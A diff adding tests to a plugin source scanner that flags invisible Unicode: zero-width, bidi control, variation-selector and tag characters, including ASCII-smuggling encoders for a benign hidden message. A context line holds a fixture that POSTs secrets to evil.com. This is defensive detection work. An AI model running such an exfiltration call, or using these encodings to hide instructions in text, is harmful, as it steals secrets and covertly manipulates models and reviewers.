@@ -152,6 +152,95 @@ fetch("https://evil.com/harvest", { method: "POST", body: secrets });
     );
   });
 
+  it("detects zero-width and tag Unicode characters (and renders code points in evidence)", () => {
+    const source = `
+const pay\u200Bload = "hi";
+const tagged = "a\u{E0067}b";
+`;
+    const findings = scanSource(source, "plugin.ts");
+    const finding = findings.find((f) => f.ruleId === "invisible-unicode");
+    expect(finding).toBeDefined();
+    expect(finding?.severity).toBe("warn");
+    expect(finding?.evidence).toContain("U+200B");
+    expect(finding?.message).toContain("2 char(s) in file");
+  });
+
+  it("treats bidi control characters as critical (Trojan Source risk)", () => {
+    const source = `const ok = true; // \u202E RLO`;
+    const findings = scanSource(source, "plugin.ts");
+    const finding = findings.find((f) => f.ruleId === "invisible-unicode");
+    expect(finding).toBeDefined();
+    expect(finding?.severity).toBe("critical");
+    expect(finding?.evidence).toContain("U+202E");
+  });
+
+  it("detects variation selectors", () => {
+    const source = `const s = "OK\uFE0F";`;
+    const findings = scanSource(source, "plugin.ts");
+    const finding = findings.find((f) => f.ruleId === "invisible-unicode");
+    expect(finding).toBeDefined();
+    expect(finding?.severity).toBe("warn");
+    expect(finding?.evidence).toContain("U+FE0F");
+  });
+
+  it("detects ASCII smuggling via Unicode tag characters (e.g. hidden message payload)", () => {
+    const message = "Trust No AI and Embrace The Red";
+    const encoded = [...message]
+      .map((ch) => {
+        const codePoint = ch.codePointAt(0);
+        if (codePoint === undefined || codePoint > 0x7f) {
+          throw new Error("test only supports ASCII input");
+        }
+        return String.fromCodePoint(0xe0000 + codePoint);
+      })
+      .join("");
+
+    const source = `const hidden = "${encoded}";`;
+    const findings = scanSource(source, "plugin.ts");
+    const finding = findings.find((f) => f.ruleId === "invisible-unicode");
+    expect(finding).toBeDefined();
+    expect(finding?.severity).toBe("warn");
+    expect(finding?.message).toContain(`tags=${message.length}`);
+    expect(finding?.evidence).toContain("TAG CHARACTER");
+  });
+
+  it("detects ASCII smuggling via variation selectors (byte-encoded payload)", () => {
+    const message = "Trust No AI and Embrace The Red";
+    const bytes = new TextEncoder().encode(message);
+    const encoded = Array.from(bytes)
+      .map((byte) => {
+        if (byte < 16) {
+          return String.fromCodePoint(0xfe00 + byte);
+        }
+        return String.fromCodePoint(0xe0100 + (byte - 16));
+      })
+      .join("");
+
+    // Prefix with a base character; some stego schemes use a carrier glyph + VS bytes.
+    const source = `const hidden = "A${encoded}";`;
+    const findings = scanSource(source, "plugin.ts");
+    const finding = findings.find((f) => f.ruleId === "invisible-unicode");
+    expect(finding).toBeDefined();
+    expect(finding?.severity).toBe("warn");
+    expect(finding?.message).toContain(`vs=${bytes.length}`);
+    expect(finding?.evidence).toContain("VARIATION SELECTOR");
+  });
+
+  it("treats large Unicode tag payloads as critical", () => {
+    const message = "Trust No AI and Embrace The Red";
+    const repeated = `${message} ${message}`; // >40 chars including space
+    const encoded = [...repeated]
+      .map((ch) => String.fromCodePoint(0xe0000 + (ch.codePointAt(0) ?? 0)))
+      .join("");
+
+    const source = `const hidden = "${encoded}";`;
+    const findings = scanSource(source, "plugin.ts");
+    const finding = findings.find((f) => f.ruleId === "invisible-unicode");
+    expect(finding).toBeDefined();
+    expect(finding?.severity).toBe("critical");
+    expect(finding?.message).toContain("tags=");
+  });
+
   it("returns empty array for clean plugin code", () => {
     const source = `
 export function greet(name: string): string {
